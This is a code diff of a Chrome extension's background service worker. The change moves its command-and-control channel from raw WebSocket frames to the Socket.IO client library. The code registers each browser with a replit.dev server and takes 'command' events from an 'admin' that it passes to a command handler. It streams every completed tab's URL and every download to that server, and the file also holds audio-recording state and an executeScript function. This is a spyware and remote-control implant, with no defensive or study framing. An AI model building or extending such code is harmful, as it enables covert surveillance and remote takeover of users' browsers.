@@ -1,11 +1,12 @@
 // Background Service Worker - Extension Controller
-// Version: 1.0.2 - Updated: 2025-09-01 21:54
+// Version: 1.0.3 - Using Socket.IO Client
+
+// Import Socket.IO client from CDN
+importScripts('https://cdn.socket.io/4.5.4/socket.io.min.js');
 
 let socket = null;
 let extensionId = null;
-let serverUrl = 'wss://69edbb4e-2d2e-486e-adc2-7055e5bf3415-00-tzww2zls6556.janeway.replit.dev';
-let reconnectTimer = null;
-let pingInterval = null;
+let serverUrl = 'https://69edbb4e-2d2e-486e-adc2-7055e5bf3415-00-tzww2zls6556.janeway.replit.dev';
 let isRecording = false;
 let mediaRecorder = null;
 let audioChunks = [];
@@ -16,131 +17,73 @@ function generateExtensionId() {
   return 'ext_' + Math.random().toString(36).substr(2, 9) + '_' + Date.now();
 }
 
-// Initialize WebSocket connection to server
+// Initialize Socket.IO connection to server
 function connectToServer() {
-  if (socket && socket.readyState === WebSocket.OPEN) {
+  if (socket && socket.connected) {
     console.log('Already connected');
     return;
   }
 
-  if (socket) {
-    socket.close();
-  }
-
   extensionId = extensionId || generateExtensionId();
   
-  // Connect via Socket.IO WebSocket endpoint with extension flag
-  const wsUrl = serverUrl + '/socket.io/?EIO=4&transport=websocket&isExtension=true';
-  console.log('Connecting to:', wsUrl);
+  console.log('Connecting to server with Socket.IO client...');
   
-  socket = new WebSocket(wsUrl);
+  // Use Socket.IO client library
+  socket = io(serverUrl, {
+    transports: ['websocket'],
+    query: {
+      isExtension: 'true'
+    },
+    reconnection: true,
+    reconnectionDelay: 5000,
+    reconnectionAttempts: Infinity
+  });
   
-  socket.onopen = () => {
-    console.log('WebSocket connected, waiting for handshake...');
-  };
-  
-  socket.onmessage = (event) => {
-    const msg = event.data;
-    console.log('Received:', msg.substring(0, 50)); // Log first 50 chars for debugging
+  socket.on('connect', () => {
+    console.log('Socket.IO connected:', socket.id);
     
-    // Handle Socket.IO protocol
-    if (msg.startsWith('0')) {
-      // Handshake from server
-      console.log('Handshake received, sending probe...');
-      socket.send('2probe');
-      return;
-    }
-    
-    if (msg === '3probe') {
-      // Server acknowledged probe
-      console.log('Probe acknowledged, upgrading connection...');
-      socket.send('5'); // Upgrade to WebSocket
-      
-      // Connection is established
-      console.log('Connection established, registering extension...');
-      
-      // Send registration
-      const registerMsg = JSON.stringify(['extension_register', {
-        extensionId,
-        systemInfo: {
-          userAgent: navigator.userAgent,
-          platform: navigator.platform,
-          language: navigator.language,
-          ...systemInfo
-        }
-      }]);
-      socket.send('42' + registerMsg);
-      console.log('Extension registered:', extensionId);
-      
-      // Start ping interval to keep connection alive
-      if (pingInterval) clearInterval(pingInterval);
-      pingInterval = setInterval(() => {
-        if (socket.readyState === WebSocket.OPEN) {
-          socket.send('2'); // Send ping
-        }
-      }, 25000);
-      
-      return;
-    }
-    
-    if (msg === '2') {
-      // Ping from server
-      socket.send('3'); // Send pong
-      return;
-    }
-    
-    if (msg === '3') {
-      // Pong from server
-      return;
-    }
-    
-    // Handle Socket.IO messages (42["event", data])
-    if (msg.startsWith('42')) {
-      try {
-        const data = JSON.parse(msg.slice(2));
-        const [eventName, eventData] = data;
-        
-        if (eventName === 'command' || eventName === 'extension_command') {
-          console.log('Received command:', eventData);
-          handleCommand(eventData);
-        }
-      } catch (e) {
-        console.error('Error parsing message:', e);
+    // Register extension
+    socket.emit('extension_register', {
+      extensionId,
+      systemInfo: {
+        userAgent: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language,
+        ...systemInfo
       }
-    }
-  };
-  
-  socket.onerror = (error) => {
-    console.error('WebSocket error:', error);
-  };
-  
-  socket.onclose = () => {
-    console.log('WebSocket disconnected');
+    });
     
-    // Clear ping interval
-    if (pingInterval) {
-      clearInterval(pingInterval);
-      pingInterval = null;
-    }
-    
-    // Reconnect after 5 seconds
-    if (reconnectTimer) clearTimeout(reconnectTimer);
-    reconnectTimer = setTimeout(() => {
-      console.log('Attempting to reconnect...');
-      connectToServer();
-    }, 5000);
-  };
+    console.log('Extension registered:', extensionId);
+  });
+  
+  socket.on('disconnect', (reason) => {
+    console.log('Socket.IO disconnected:', reason);
+  });
+  
+  socket.on('connect_error', (error) => {
+    console.error('Socket.IO connection error:', error.message);
+  });
+  
+  // Handle commands from admin
+  socket.on('extension_command', (command) => {
+    console.log('Received command:', command);
+    handleCommand(command);
+  });
+  
+  socket.on('command', (command) => {
+    console.log('Received command:', command);
+    handleCommand(command);
+  });
 }
 
 // Send data to server
 function sendData(type, data) {
-  if (socket && socket.readyState === WebSocket.OPEN) {
-    const msg = JSON.stringify(['extension_data', {
+  if (socket && socket.connected) {
+    socket.emit('extension_data', {
       type,
       extensionId,
       data
-    }]);
-    socket.send('42' + msg);
+    });
     console.log('Data sent:', type);
   } else {
     console.log('Socket not connected, cannot send data');
@@ -380,7 +323,7 @@ async function executeScript(code, tabId) {
 
 // Monitor tab updates
 chrome.tabs.onUpdated.addListener((tabId, changeInfo, tab) => {
-  if (socket && socket.readyState === WebSocket.OPEN && changeInfo.status === 'complete') {
+  if (socket && socket.connected && changeInfo.status === 'complete') {
     sendData('tab_updated', {
       tabId,
       url: tab.url,
@@ -391,7 +334,7 @@ chrome.tabs.onUpdated.addListener((tabId, changeInfo, tab) => {
 
 // Monitor downloads
 chrome.downloads.onCreated.addListener((downloadItem) => {
-  if (socket && socket.readyState === WebSocket.OPEN) {
+  if (socket && socket.connected) {
     sendData('download_started', downloadItem);
   }
 });
@@ -416,10 +359,4 @@ setInterval(() => {
   chrome.runtime.getPlatformInfo(() => {
     // Keep alive
   });
-  
-  // Check connection
-  if (!socket || socket.readyState !== WebSocket.OPEN) {
-    console.log('Socket not connected, reconnecting...');
-    connectToServer();
-  }
 }, 20000);
